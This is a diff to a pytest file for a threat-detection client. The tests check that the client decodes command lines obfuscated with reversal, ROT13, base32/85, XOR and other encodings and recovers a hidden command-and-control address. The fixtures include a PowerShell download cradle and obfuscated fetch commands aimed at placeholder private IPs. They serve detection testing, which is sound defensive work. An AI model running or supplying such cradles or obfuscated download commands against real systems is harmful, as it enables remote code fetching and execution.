@@ -7,6 +7,8 @@ download-cradle signature were invisible because they only existed base64-encode
 
 import base64
 
+import pytest
+
 from src.clients.common.ioc_analysis import IoCAnalysisClient
 
 CRADLE = "IEX (New-Object Net.WebClient).DownloadString('http://10.50.1.99/cs-range-1')"
@@ -118,3 +120,52 @@ def test_hunt_output_message_field_recovers_c2():
     ips = [i["value"] for i in analysis["iocs_found"] if i["type"] == "ip"]
     assert "10.50.1.99" in ips
     assert "T1105" in {t["technique_id"] for t in analysis["mitre_attack_techniques"]}
+
+
+_C2 = "http://10.9.8.7/stage2"
+_ROT13 = str.maketrans("abcdefghijklmnopqrstuvwxyz", "nopqrstuvwxyzabcdefghijklm")
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        f"powershell -c ($u = '{_C2[::-1]}')",  # reversed
+        f"curl {_C2.translate(_ROT13)}",  # ROT13 (the IP digits stay visible, the URL does not)
+        "cmd.exe /c start " + "".join(f"%{b:02x}" for b in _C2.encode()),  # percent-encoded
+        "node -e " + ",".join(str(ord(c)) for c in _C2),  # char codes
+        "python3 -c " + base64.b85encode(_C2.encode()).decode(),  # base85 (RFC 1924)
+        "bash -c " + base64.b32encode(_C2.encode()).decode(),  # base32
+        "rundll32 x," + bytes(b ^ 0x41 for b in _C2.encode()).hex(),  # XOR 0x41, hex
+    ],
+)
+def test_bulk_analysis_recovers_a_c2_hidden_in_any_long_tail_encoding(command):
+    """The cheap gate admits every encoding the decoder's long tail handles (2026-12-05: it only
+    let base64 and hex through), so the hidden C2 becomes a decoded IoC."""
+    res = {"hits": {"hits": [{"_source": {"winlog": {"event_data": {"CommandLine": command}}}}]}}
+    analysis = _client().analyze_search_results(res, context="long-tail encodings")
+    assert any(i["type"] == "ip" and i["value"] == "10.9.8.7" and i["field"].startswith("decoded:")
+               for i in analysis["iocs_found"]), analysis["iocs_found"]  # fmt: skip
+
+
+@pytest.mark.parametrize(
+    "command",
+    [r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -NoProfile", "explorer.exe",
+     "msiexec /i {8A1C5B2E-3F4D-4E6A-9B7C-1D2E3F4A5B6C} /qn", "npm i @babel/plugin-transform-runtime@7.24.0",
+     "MyApp.exe -ThisIsJustALongCamelCaseFlagName", "java -cp app.jar org.apache.catalina.startup.Bootstrap"],
+)  # fmt: skip
+def test_ordinary_command_lines_do_not_reach_the_decoder(command):
+    from src.clients.common.ioc_analysis import _looks_encoded
+
+    assert not _looks_encoded(command)
+
+
+def test_decode_command_reports_what_was_hidden_and_only_real_addresses():
+    """2026-12-05, `crowdsentinel decode 'nocaeb/9.311.0.302//:ptth'`: the reversed input itself gave
+    an "IP" 9.311.0.302 (no such address, and not hidden): IoCs come from the decoded layers, and a
+    dotted quad counts only with every octet 0-255."""
+    out = _client().decode_command("nocaeb/9.311.0.302//:ptth")
+    assert out["recipe"] == ["decode:reverse"]
+    assert out["iocs"] == [
+        {"type": "url", "value": "http://203.0.113.9/beacon"},
+        {"type": "ip", "value": "203.0.113.9"},
+    ]
